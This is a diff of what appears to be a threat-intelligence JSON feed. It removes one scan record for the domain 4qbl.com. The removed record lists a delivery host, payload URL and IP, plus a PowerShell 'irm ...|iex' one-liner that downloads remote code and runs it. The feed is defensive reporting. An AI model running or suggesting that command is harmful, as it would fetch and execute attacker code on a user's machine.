@@ -1086,24 +1086,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxpsrmgl010w0omli7ev98cp",
     "ScannedAt": "2026-12-16T07:16:39.490000+00:00"
-  },
-  {
-    "UrlDomain": "4qbl.com",
-    "DeliveryUrl": [
-      "browser.older-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browser.older-codes.beer/625d2a36bbf7c0d4"
-    ],
-    "IP": [
-      "50.6.160.33"
-    ],
-    "Related": [],
-    "Payload": "irm 'browser.older-codes.beer/625d2a36bbf7c0d4'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browser.older-codes.beer/625d2a36bbf7c0d4"
-    ],
-    "ReportId": "cmxprbopr00za0oml0xwsf1gp",
-    "ScannedAt": "2026-12-16T06:36:16.267000+00:00"
   }
 ]
